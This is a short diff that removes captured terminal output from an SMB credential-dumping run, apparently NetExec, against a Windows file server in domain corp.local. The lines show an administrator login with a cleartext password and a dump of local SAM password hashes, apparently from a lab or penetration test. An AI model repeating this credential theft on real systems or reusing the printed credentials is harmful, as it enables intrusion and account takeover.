@@ -1,9 +1,0 @@
-[1m[34mSMB[0m         10.10.14.7      445    SRV-FILES        [1m[34m[*][0m Windows Server 2022 Build 20348 x64 (name:SRV-FILES) (domain:corp.local) (signing:False) (SMBv1:False)
-[1m[34mSMB[0m         10.10.14.7      445    SRV-FILES        [1m[32m[+][0m corp.local\administrator:Passw0rd!2026 [1m[33m(Pwn3d!)[0m
-[1m[34mSMB[0m         10.10.14.7      445    SRV-FILES        [1m[34m[*][0m Dumping SAM hashes
-[1m[34mSMB[0m         10.10.14.7      445    SRV-FILES        [1m[33mAdministrator:500:aad3b435b51404eeaad3b435b51404ee:8f2c41d07b3e9a65c1d4f0b27a9e3c58:::[0m
-[1m[34mSMB[0m         10.10.14.7      445    SRV-FILES        [1m[33mGuest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::[0m
-[1m[34mSMB[0m         10.10.14.7      445    SRV-FILES        [1m[33mDefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::[0m
-[1m[34mSMB[0m         10.10.14.7      445    SRV-FILES        [1m[33mWDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:c39f2beb3d2ec06a62cb887fb391dee0:::[0m
-[1m[34mSMB[0m         10.10.14.7      445    SRV-FILES        [1m[33mlocaladmin:1001:aad3b435b51404eeaad3b435b51404ee:5b1e8a0f47d3c2966ae07f1b9d24c3a8:::[0m
-[1m[34mSMB[0m         10.10.14.7      445    SRV-FILES        [1m[32m[+][0m Added 5 SAM hashes to the database
